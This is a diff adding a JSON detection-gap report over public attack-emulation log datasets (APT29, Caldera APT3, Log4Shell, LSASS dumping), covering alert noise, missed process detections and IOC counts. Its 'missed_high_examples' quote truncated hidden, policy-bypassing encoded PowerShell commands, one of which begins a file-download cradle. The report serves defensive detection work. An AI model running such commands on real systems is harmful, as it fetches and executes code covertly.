@@ -1,0 +1,893 @@
+{
+  "total_archives": 6,
+  "total_events_json": 941181,
+  "total_lines": 941181,
+  "total_uncompressed_mb": 2340.11,
+  "total_process_alerts": 241496,
+  "total_svchost_fp_noise": 241496,
+  "total_non_noise_process_hits": 0,
+  "total_email_alerts": 0,
+  "total_proc_create": 2374,
+  "total_high_risk_cmd": 12,
+  "total_high_risk_cmd_missed": 12,
+  "total_attack_keyword_cmd_missed": 186,
+  "total_lsass_access": 1189,
+  "total_ps4104_suspicious": 127,
+  "total_oversize_events": 0,
+  "sqlite_benchmark": {
+    "events_ingested": 2000,
+    "elapsed_seconds": 0.203,
+    "events_per_second": 9858.6,
+    "alerts_created": 43,
+    "sqlite_db_mb": 5.97,
+    "projected_mb_per_100k_events": 298.6
+  },
+  "datasets": [
+    {
+      "file": "apt29_day1_zeek_nashua.zip",
+      "compressed_mb": 0.07,
+      "uncompressed_stream_mb": 1.0,
+      "members": [
+        "conn.log",
+        "dce_rpc.log",
+        "dns.log",
+        "dpd.log",
+        "files.log",
+        "kerberos.log",
+        "notice.log",
+        "smb_files.log",
+        "smb_mapping.log",
+        "ssl.log"
+      ],
+      "total_lines": 1725,
+      "json_ok": 1725,
+      "json_fail": 0,
+      "non_json_comment_lines": 0,
+      "oversize_events_gt_128kb": 0,
+      "upload_batches_at_500_limit": 4,
+      "missing_host": 1725,
+      "distinct_hosts": 0,
+      "distinct_users": 0,
+      "top_channels": [
+        [
+          "unknown",
+          1725
+        ]
+      ],
+      "top_event_ids": [],
+      "alerts": {
+        "email_rule_hits": 0,
+        "process_rule_hits": 0,
+        "svchost_non_eid1_fp_noise": 0,
+        "non_noise_process_hits": 0,
+        "by_event_id": {},
+        "top_pairs": []
+      },
+      "process_creation_gap": {
+        "total_proc_create_eid_1_4688": 0,
+        "alerted_by_current_rule": 0,
+        "unique_cmd_tuples": 0,
+        "cmd_analyzer_high_risk_gte_60": 0,
+        "cmd_analyzer_high_risk_missed": 0,
+        "cmd_analyzer_med_risk_35_59": 0,
+        "cmd_analyzer_med_risk_missed": 0,
+        "cmd_decoded_base64": 0,
+        "attack_keyword_cmd_missed": 0,
+        "missed_high_examples": []
+      },
+      "non_process_blind_spots": {
+        "lsass_process_access_eid10": 0,
+        "create_remote_thread_eid8": 0,
+        "powershell_scriptblock_4104": 0,
+        "powershell_scriptblock_suspicious": 0,
+        "network_connect_eid3": 0,
+        "dns_query_eid22": 0,
+        "scheduled_task_4698": 0,
+        "service_install_7045_4697": 0,
+        "logon_events_4624_4625_4648": 0,
+        "log4shell_jndi_strings": 0
+      },
+      "ioc_volume": {
+        "unique_sha256": 0,
+        "unique_public_dest_ips": 0,
+        "unique_dns_domains": 10
+      },
+      "scan_seconds": 0.08
+    },
+    {
+      "file": "apt29_evals_day1_manual.zip",
+      "compressed_mb": 13.3,
+      "uncompressed_stream_mb": 367.3,
+      "members": [
+        "apt29_evals_day1_manual_2020-05-01225525.json"
+      ],
+      "total_lines": 196081,
+      "json_ok": 196081,
+      "json_fail": 0,
+      "non_json_comment_lines": 0,
+      "oversize_events_gt_128kb": 0,
+      "upload_batches_at_500_limit": 393,
+      "missing_host": 0,
+      "distinct_hosts": 1,
+      "distinct_users": 25,
+      "top_channels": [
+        [
+          "Microsoft-Windows-Sysmon/Operational",
+          143884
+        ],
+        [
+          "Security",
+          28627
+        ],
+        [
+          "security",
+          12375
+        ],
+        [
+          "Microsoft-Windows-PowerShell/Operational",
+          5694
+        ],
+        [
+          "Windows PowerShell",
+          5285
+        ],
+        [
+          "System",
+          91
+        ],
+        [
+          "Microsoft-Windows-WMI-Activity/Operational",
+          90
+        ],
+        [
+          "Microsoft-Windows-TerminalServices-RemoteConnectionManager/Operational",
+          15
+        ]
+      ],
+      "top_event_ids": [
+        {
+          "eid": "12",
+          "label": "Sysmon Registry Object",
+          "count": 61152
+        },
+        {
+          "eid": "10",
+          "label": "Sysmon ProcessAccess",
+          "count": 39286
+        },
+        {
+          "eid": "7",
+          "label": "Sysmon Image Load",
+          "count": 20259
+        },
+        {
+          "eid": "13",
+          "label": "Sysmon Registry Value Set",
+          "count": 17542
+        },
+        {
+          "eid": "4658",
+          "label": "Other",
+          "count": 10973
+        },
+        {
+          "eid": "4656",
+          "label": "Other",
+          "count": 5497
+        },
+        {
+          "eid": "4690",
+          "label": "Other",
+          "count": 5471
+        },
+        {
+          "eid": "4663",
+          "label": "Other",
+          "count": 5337
+        },
+        {
+          "eid": "800",
+          "label": "Other",
+          "count": 5113
+        },
+        {
+          "eid": "4103",
+          "label": "PowerShell Module Logging",
+          "count": 5080
+        },
+        {
+          "eid": "5156",
+          "label": "Other",
+          "count": 3163
+        },
+        {
+          "eid": "5447",
+          "label": "Other",
+          "count": 2587
+        }
+      ],
+      "alerts": {
+        "email_rule_hits": 0,
+        "process_rule_hits": 35222,
+        "svchost_non_eid1_fp_noise": 35222,
+        "non_noise_process_hits": 0,
+        "by_event_id": {
+          "12": 16859,
+          "13": 12426,
+          "7": 5068,
+          "11": 421,
+          "9": 152,
+          "3": 101,
+          "18": 68,
+          "5": 61,
+          "22": 24,
+          "17": 18
+        },
+        "top_pairs": [
+          [
+            "<empty> -> svchost.exe",
+            35222
+          ]
+        ]
+      },
+      "process_creation_gap": {
+        "total_proc_create_eid_1_4688": 910,
+        "alerted_by_current_rule": 0,
+        "unique_cmd_tuples": 313,
+        "cmd_analyzer_high_risk_gte_60": 2,
+        "cmd_analyzer_high_risk_missed": 2,
+        "cmd_analyzer_med_risk_35_59": 4,
+        "cmd_analyzer_med_risk_missed": 4,
+        "cmd_decoded_base64": 2,
+        "attack_keyword_cmd_missed": 44,
+        "missed_high_examples": [
+          {
+            "eid": "4688",
+            "parent": "powershell.exe",
+            "process": "powershell.exe",
+            "risk_score": 80,
+            "lolbins": [
+              "powershell.exe"
+            ],
+            "cmd_preview": "\"C:\\windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe\" -nop -w hidden -e aQBmACgAWwBJAG4AdABQAHQAcgBdADoAOgBTAGkAegBlACAALQBlAHEAIAA0ACkAewAkAGIAPQAkAGUAbgB2ADoAdwBpAG4AZABpAH"
+          },
+          {
+            "eid": "1",
+            "parent": "powershell.exe",
+            "process": "powershell.exe",
+            "risk_score": 80,
+            "lolbins": [
+              "powershell.exe"
+            ],
+            "cmd_preview": "\"C:\\windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe\" -nop -w hidden -e aQBmACgAWwBJAG4AdABQAHQAcgBdADoAOgBTAGkAegBlACAALQBlAHEAIAA0ACkAewAkAGIAPQAkAGUAbgB2ADoAdwBpAG4AZABpAH"
+          }
+        ]
+      },
+      "non_process_blind_spots": {
+        "lsass_process_access_eid10": 326,
+        "create_remote_thread_eid8": 95,
+        "powershell_scriptblock_4104": 414,
+        "powershell_scriptblock_suspicious": 10,
+        "network_connect_eid3": 1230,
+        "dns_query_eid22": 82,
+        "scheduled_task_4698": 0,
+        "service_install_7045_4697": 28,
+        "logon_events_4624_4625_4648": 312,
+        "log4shell_jndi_strings": 0
+      },
+      "ioc_volume": {
+        "unique_sha256": 1741,
+        "unique_public_dest_ips": 82,
+        "unique_dns_domains": 29
+      },
+      "scan_seconds": 10.08
+    },
+    {
+      "file": "apt29_evals_day2_manual.zip",
+      "compressed_mb": 41.04,
+      "uncompressed_stream_mb": 1634.98,
+      "members": [
+        "apt29_evals_day2_manual_2020-05-02035409.json"
+      ],
+      "total_lines": 587286,
+      "json_ok": 587286,
+      "json_fail": 0,
+      "non_json_comment_lines": 0,
+      "oversize_events_gt_128kb": 0,
+      "upload_batches_at_500_limit": 1175,
+      "missing_host": 0,
+      "distinct_hosts": 1,
+      "distinct_users": 35,
+      "top_channels": [
+        [
+          "Microsoft-Windows-Sysmon/Operational",
+          407265
+        ],
+        [
+          "Windows PowerShell",
+          69084
+        ],
+        [
+          "Microsoft-Windows-PowerShell/Operational",
+          60372
+        ],
+        [
+          "Security",
+          27207
+        ],
+        [
+          "security",
+          22854
+        ],
+        [
+          "Microsoft-Windows-Windows Firewall With Advanced Security/Firewall",
+          292
+        ],
+        [
+          "System",
+          105
+        ],
+        [
+          "Microsoft-Windows-WMI-Activity/Operational",
+          81
+        ]
+      ],
+      "top_event_ids": [
+        {
+          "eid": "12",
+          "label": "Sysmon Registry Object",
+          "count": 162895
+        },
+        {
+          "eid": "13",
+          "label": "Sysmon Registry Value Set",
+          "count": 101231
+        },
+        {
+          "eid": "10",
+          "label": "Sysmon ProcessAccess",
+          "count": 99219
+        },
+        {
+          "eid": "800",
+          "label": "Other",
+          "count": 68990
+        },
+        {
+          "eid": "4103",
+          "label": "PowerShell Module Logging",
+          "count": 59547
+        },
+        {
+          "eid": "7",
+          "label": "Sysmon Image Load",
+          "count": 32012
+        },
+        {
+          "eid": "4658",
+          "label": "Other",
+          "count": 11164
+        },
+        {
+          "eid": "4656",
+          "label": "Other",
+          "count": 5640
+        },
+        {
+          "eid": "4690",
+          "label": "Other",
+          "count": 5558
+        },
+        {
+          "eid": "11",
+          "label": "Sysmon FileCreate",
+          "count": 5481
+        },
+        {
+          "eid": "4663",
+          "label": "Other",
+          "count": 5259
+        },
+        {
+          "eid": "5158",
+          "label": "Other",
+          "count": 4504
+        }
+      ],
+      "alerts": {
+        "email_rule_hits": 0,
+        "process_rule_hits": 204791,
+        "svchost_non_eid1_fp_noise": 204791,
+        "non_noise_process_hits": 0,
+        "by_event_id": {
+          "12": 104919,
+          "13": 87521,
+          "7": 8556,
+          "11": 2820,
+          "23": 423,
+          "9": 178,
+          "3": 130,
+          "5": 103,
+          "18": 74,
+          "22": 40
+        },
+        "top_pairs": [
+          [
+            "<empty> -> svchost.exe",
+            204791
+          ]
+        ]
+      },
+      "process_creation_gap": {
+        "total_proc_create_eid_1_4688": 1140,
+        "alerted_by_current_rule": 0,
+        "unique_cmd_tuples": 341,
+        "cmd_analyzer_high_risk_gte_60": 10,
+        "cmd_analyzer_high_risk_missed": 10,
+        "cmd_analyzer_med_risk_35_59": 3,
+        "cmd_analyzer_med_risk_missed": 3,
+        "cmd_decoded_base64": 10,
+        "attack_keyword_cmd_missed": 53,
+        "missed_high_examples": [
+          {
+            "eid": "4688",
+            "parent": "control.exe",
+            "process": "powershell.exe",
+            "risk_score": 100,
+            "lolbins": [
+              "powershell.exe"
+            ],
+            "cmd_preview": "\"PowerShell.exe\" -exec bypass -Noninteractive -windowstyle hidden -e WwBTAHkAcwB0AGUAbQAuAE4AZQB0AC4AUwBlAHIAdgBpAGMAZQBQAG8AaQBuAHQATQBhAG4AYQBnAGUAcgBdADoAOgBTAGUAcgB2AGUAcgBDAGU"
+          },
+          {
+            "eid": "1",
+            "parent": "control.exe",
+            "process": "powershell.exe",
+            "risk_score": 100,
+            "lolbins": [
+              "powershell.exe"
+            ],
+            "cmd_preview": "\"PowerShell.exe\" -exec bypass -Noninteractive -windowstyle hidden -e WwBTAHkAcwB0AGUAbQAuAE4AZQB0AC4AUwBlAHIAdgBpAGMAZQBQAG8AaQBuAHQATQBhAG4AYQBnAGUAcgBdADoAOgBTAGUAcgB2AGUAcgBDAGU"
+          },
+          {
+            "eid": "1",
+            "parent": "wmiprvse.exe",
+            "process": "powershell.exe",
+            "risk_score": 100,
+            "lolbins": [
+              "powershell.exe"
+            ],
+            "cmd_preview": "powershell.exe -enc JAB3AGMAIAA9ACAATgBlAHcALQBPAGIAagBlAGMAdAAgAFMAeQBzAHQAZQBtAC4ATgBlAHQALgBXAGUAYgBDAGwAaQBlAG4AdAA7ACAAJAB3AGMALgBEAG8AdwBuAGwAbwBhAGQARgBpAGwAZQAoACIAaAB0AHQA"
+          },
+          {
+            "eid": "4688",
+            "parent": "wmiprvse.exe",
+            "process": "powershell.exe",
+            "risk_score": 100,
+            "lolbins": [
+              "powershell.exe"
+            ],
+            "cmd_preview": "powershell.exe -enc JAB3AGMAIAA9ACAATgBlAHcALQBPAGIAagBlAGMAdAAgAFMAeQBzAHQAZQBtAC4ATgBlAHQALgBXAGUAYgBDAGwAaQBlAG4AdAA7ACAAJAB3AGMALgBEAG8AdwBuAGwAbwBhAGQARgBpAGwAZQAoACIAaAB0AHQA"
+          },
+          {
+            "eid": "4688",
+            "parent": "wmiprvse.exe",
+            "process": "powershell.exe",
+            "risk_score": 100,
+            "lolbins": [
+              "powershell.exe"
+            ],
+            "cmd_preview": "powershell -exec bypass -Noninteractive -windowstyle hidden -e WwBTAHkAcwB0AGUAbQAuAE4AZQB0AC4AUwBlAHIAdgBpAGMAZQBQAG8AaQBuAHQATQBhAG4AYQBnAGUAcgBdADoAOgBTAGUAcgB2AGUAcgBDAGUAcgB0A"
+          },
+          {
+            "eid": "4688",
+            "parent": "wmiprvse.exe",
+            "process": "powershell.exe",
+            "risk_score": 100,
+            "lolbins": [
+              "powershell.exe"
+            ],
+            "cmd_preview": "powershell -exec bypass -Noninteractive -windowstyle hidden -e WwBTAHkAcwB0AGUAbQAuAE4AZQB0AC4AUwBlAHIAdgBpAGMAZQBQAG8AaQBuAHQATQBhAG4AYQBnAGUAcgBdADoAOgBTAGUAcgB2AGUAcgBDAGUAcgB0A"
+          },
+          {
+            "eid": "4688",
+            "parent": "wmiprvse.exe",
+            "process": "powershell.exe",
+            "risk_score": 100,
+            "lolbins": [
+              "powershell.exe"
+            ],
+            "cmd_preview": "powershell -exec bypass -Noninteractive -windowstyle hidden -e WwBTAHkAcwB0AGUAbQAuAE4AZQB0AC4AUwBlAHIAdgBpAGMAZQBQAG8AaQBuAHQATQBhAG4AYQBnAGUAcgBdADoAOgBTAGUAcgB2AGUAcgBDAGUAcgB0A"
+          },
+          {
+            "eid": "1",
+            "parent": "wmiprvse.exe",
+            "process": "powershell.exe",
+            "risk_score": 100,
+            "lolbins": [
+              "powershell.exe"
+            ],
+            "cmd_preview": "powershell -exec bypass -Noninteractive -windowstyle hidden -e WwBTAHkAcwB0AGUAbQAuAE4AZQB0AC4AUwBlAHIAdgBpAGMAZQBQAG8AaQBuAHQATQBhAG4AYQBnAGUAcgBdADoAOgBTAGUAcgB2AGUAcgBDAGUAcgB0A"
+          },
+          {
+            "eid": "1",
+            "parent": "wmiprvse.exe",
+            "process": "powershell.exe",
+            "risk_score": 100,
+            "lolbins": [
+              "powershell.exe"
+            ],
+            "cmd_preview": "powershell -exec bypass -Noninteractive -windowstyle hidden -e WwBTAHkAcwB0AGUAbQAuAE4AZQB0AC4AUwBlAHIAdgBpAGMAZQBQAG8AaQBuAHQATQBhAG4AYQBnAGUAcgBdADoAOgBTAGUAcgB2AGUAcgBDAGUAcgB0A"
+          },
+          {
+            "eid": "1",
+            "parent": "wmiprvse.exe",
+            "process": "powershell.exe",
+            "risk_score": 100,
+            "lolbins": [
+              "powershell.exe"
+            ],
+            "cmd_preview": "powershell -exec bypass -Noninteractive -windowstyle hidden -e WwBTAHkAcwB0AGUAbQAuAE4AZQB0AC4AUwBlAHIAdgBpAGMAZQBQAG8AaQBuAHQATQBhAG4AYQBnAGUAcgBdADoAOgBTAGUAcgB2AGUAcgBDAGUAcgB0A"
+          }
+        ]
+      },
+      "non_process_blind_spots": {
+        "lsass_process_access_eid10": 592,
+        "create_remote_thread_eid8": 103,
+        "powershell_scriptblock_4104": 716,
+        "powershell_scriptblock_suspicious": 68,
+        "network_connect_eid3": 2187,
+        "dns_query_eid22": 146,
+        "scheduled_task_4698": 1,
+        "service_install_7045_4697": 18,
+        "logon_events_4624_4625_4648": 324,
+        "log4shell_jndi_strings": 0
+      },
+      "ioc_volume": {
+        "unique_sha256": 2568,
+        "unique_public_dest_ips": 152,
+        "unique_dns_domains": 54
+      },
+      "scan_seconds": 37.26
+    },
+    {
+      "file": "apt3_caldera_day1.tar.gz",
+      "compressed_mb": 12.02,
+      "uncompressed_stream_mb": 234.86,
+      "members": [
+        "caldera_attack_evals_round1_day1_2019-10-20201108.json"
+      ],
+      "total_lines": 101904,
+      "json_ok": 101904,
+      "json_fail": 0,
+      "non_json_comment_lines": 0,
+      "oversize_events_gt_128kb": 0,
+      "upload_batches_at_500_limit": 204,
+      "missing_host": 0,
+      "distinct_hosts": 1,
+      "distinct_users": 0,
+      "top_channels": [
+        [
+          "unknown",
+          101904
+        ]
+      ],
+      "top_event_ids": [],
+      "alerts": {
+        "email_rule_hits": 0,
+        "process_rule_hits": 0,
+        "svchost_non_eid1_fp_noise": 0,
+        "non_noise_process_hits": 0,
+        "by_event_id": {},
+        "top_pairs": []
+      },
+      "process_creation_gap": {
+        "total_proc_create_eid_1_4688": 0,
+        "alerted_by_current_rule": 0,
+        "unique_cmd_tuples": 0,
+        "cmd_analyzer_high_risk_gte_60": 0,
+        "cmd_analyzer_high_risk_missed": 0,
+        "cmd_analyzer_med_risk_35_59": 0,
+        "cmd_analyzer_med_risk_missed": 0,
+        "cmd_decoded_base64": 0,
+        "attack_keyword_cmd_missed": 0,
+        "missed_high_examples": []
+      },
+      "non_process_blind_spots": {
+        "lsass_process_access_eid10": 0,
+        "create_remote_thread_eid8": 0,
+        "powershell_scriptblock_4104": 0,
+        "powershell_scriptblock_suspicious": 0,
+        "network_connect_eid3": 0,
+        "dns_query_eid22": 0,
+        "scheduled_task_4698": 0,
+        "service_install_7045_4697": 0,
+        "logon_events_4624_4625_4648": 0,
+        "log4shell_jndi_strings": 0
+      },
+      "ioc_volume": {
+        "unique_sha256": 0,
+        "unique_public_dest_ips": 0,
+        "unique_dns_domains": 0
+      },
+      "scan_seconds": 5.52
+    },
+    {
+      "file": "log4shell_sysmon_java.zip",
+      "compressed_mb": 0.03,
+      "uncompressed_stream_mb": 0.51,
+      "members": [
+        "sysmon_log4shell_cve2021_44228_java_serialized_object_2022-05-13045800.json"
+      ],
+      "total_lines": 487,
+      "json_ok": 487,
+      "json_fail": 0,
+      "non_json_comment_lines": 0,
+      "oversize_events_gt_128kb": 0,
+      "upload_batches_at_500_limit": 1,
+      "missing_host": 0,
+      "distinct_hosts": 1,
+      "distinct_users": 0,
+      "top_channels": [
+        [
+          "Microsoft-Windows-Sysmon/Operational",
+          487
+        ]
+      ],
+      "top_event_ids": [
+        {
+          "eid": "12",
+          "label": "Sysmon Registry Object",
+          "count": 292
+        },
+        {
+          "eid": "7",
+          "label": "Sysmon Image Load",
+          "count": 155
+        },
+        {
+          "eid": "10",
+          "label": "Sysmon ProcessAccess",
+          "count": 12
+        },
+        {
+          "eid": "18",
+          "label": "Sysmon PipeEvent Connected",
+          "count": 6
+        },
+        {
+          "eid": "3",
+          "label": "Sysmon Network Connect",
+          "count": 5
+        },
+        {
+          "eid": "11",
+          "label": "Sysmon FileCreate",
+          "count": 4
+        },
+        {
+          "eid": "17",
+          "label": "Sysmon PipeEvent Created",
+          "count": 4
+        },
+        {
+          "eid": "26",
+          "label": "Other",
+          "count": 3
+        },
+        {
+          "eid": "22",
+          "label": "Sysmon DNSQuery",
+          "count": 2
+        },
+        {
+          "eid": "5",
+          "label": "Other",
+          "count": 2
+        },
+        {
+          "eid": "1",
+          "label": "Sysmon Process Create",
+          "count": 2
+        }
+      ],
+      "alerts": {
+        "email_rule_hits": 0,
+        "process_rule_hits": 0,
+        "svchost_non_eid1_fp_noise": 0,
+        "non_noise_process_hits": 0,
+        "by_event_id": {},
+        "top_pairs": []
+      },
+      "process_creation_gap": {
+        "total_proc_create_eid_1_4688": 2,
+        "alerted_by_current_rule": 0,
+        "unique_cmd_tuples": 1,
+        "cmd_analyzer_high_risk_gte_60": 0,
+        "cmd_analyzer_high_risk_missed": 0,
+        "cmd_analyzer_med_risk_35_59": 0,
+        "cmd_analyzer_med_risk_missed": 0,
+        "cmd_decoded_base64": 0,
+        "attack_keyword_cmd_missed": 0,
+        "missed_high_examples": []
+      },
+      "non_process_blind_spots": {
+        "lsass_process_access_eid10": 0,
+        "create_remote_thread_eid8": 0,
+        "powershell_scriptblock_4104": 0,
+        "powershell_scriptblock_suspicious": 0,
+        "network_connect_eid3": 5,
+        "dns_query_eid22": 2,
+        "scheduled_task_4698": 0,
+        "service_install_7045_4697": 0,
+        "logon_events_4624_4625_4648": 0,
+        "log4shell_jndi_strings": 0
+      },
+      "ioc_volume": {
+        "unique_sha256": 0,
+        "unique_public_dest_ips": 0,
+        "unique_dns_domains": 0
+      },
+      "scan_seconds": 0.02
+    },
+    {
+      "file": "lsass_campaign_01_logonpasswords.zip",
+      "compressed_mb": 3.25,
+      "uncompressed_stream_mb": 101.46,
+      "members": [
+        "metasploit_logonpasswords_lsass_memory_dump.json"
+      ],
+      "total_lines": 53698,
+      "json_ok": 53698,
+      "json_fail": 0,
+      "non_json_comment_lines": 0,
+      "oversize_events_gt_128kb": 0,
+      "upload_batches_at_500_limit": 108,
+      "missing_host": 0,
+      "distinct_hosts": 1,
+      "distinct_users": 9,
+      "top_channels": [
+        [
+          "Microsoft-Windows-Sysmon/Operational",
+          47906
+        ],
+        [
+          "Microsoft-Windows-PowerShell/Operational",
+          3081
+        ],
+        [
+          "Security",
+          2153
+        ],
+        [
+          "Windows PowerShell",
+          472
+        ],
+        [
+          "Application",
+          82
+        ],
+        [
+          "System",
+          4
+        ]
+      ],
+      "top_event_ids": [
+        {
+          "eid": "10",
+          "label": "Sysmon ProcessAccess",
+          "count": 30414
+        },
+        {
+          "eid": "7",
+          "label": "Sysmon Image Load",
+          "count": 8033
+        },
+        {
+          "eid": "13",
+          "label": "Sysmon Registry Value Set",
+          "count": 3310
+        },
+        {
+          "eid": "12",
+          "label": "Sysmon Registry Object",
+          "count": 3166
+        },
+        {
+          "eid": "18",
+          "label": "Sysmon PipeEvent Connected",
+          "count": 1587
+        },
+        {
+          "eid": "4105",
+          "label": "Other",
+          "count": 1240
+        },
+        {
+          "eid": "4106",
+          "label": "Other",
+          "count": 1239
+        },
+        {
+          "eid": "4658",
+          "label": "Other",
+          "count": 466
+        },
+        {
+          "eid": "800",
+          "label": "Other",
+          "count": 456
+        },
+        {
+          "eid": "4103",
+          "label": "PowerShell Module Logging",
+          "count": 449
+        },
+        {
+          "eid": "4673",
+          "label": "Other",
+          "count": 341
+        },
+        {
+          "eid": "11",
+          "label": "Sysmon FileCreate",
+          "count": 279
+        }
+      ],
+      "alerts": {
+        "email_rule_hits": 0,
+        "process_rule_hits": 1483,
+        "svchost_non_eid1_fp_noise": 1483,
+        "non_noise_process_hits": 0,
+        "by_event_id": {
+          "12": 621,
+          "7": 321,
+          "13": 154,
+          "11": 119,
+          "28": 98,
+          "3": 85,
+          "26": 73,
+          "22": 6,
+          "18": 4,
+          "9": 1
+        },
+        "top_pairs": [
+          [
+            "<empty> -> svchost.exe",
+            1483
+          ]
+        ]
+      },
+      "process_creation_gap": {
+        "total_proc_create_eid_1_4688": 322,
+        "alerted_by_current_rule": 0,
+        "unique_cmd_tuples": 181,
+        "cmd_analyzer_high_risk_gte_60": 0,
+        "cmd_analyzer_high_risk_missed": 0,
+        "cmd_analyzer_med_risk_35_59": 4,
+        "cmd_analyzer_med_risk_missed": 4,
+        "cmd_decoded_base64": 0,
+        "attack_keyword_cmd_missed": 89,
+        "missed_high_examples": []
+      },
+      "non_process_blind_spots": {
+        "lsass_process_access_eid10": 271,
+        "create_remote_thread_eid8": 1,
+        "powershell_scriptblock_4104": 146,
+        "powershell_scriptblock_suspicious": 49,
+        "network_connect_eid3": 140,
+        "dns_query_eid22": 51,
+        "scheduled_task_4698": 0,
+        "service_install_7045_4697": 2,
+        "logon_events_4624_4625_4648": 6,
+        "log4shell_jndi_strings": 0
+      },
+      "ioc_volume": {
+        "unique_sha256": 631,
+        "unique_public_dest_ips": 5,
+        "unique_dns_domains": 8
+      },
+      "scan_seconds": 3.08
+    }
+  ]
+}
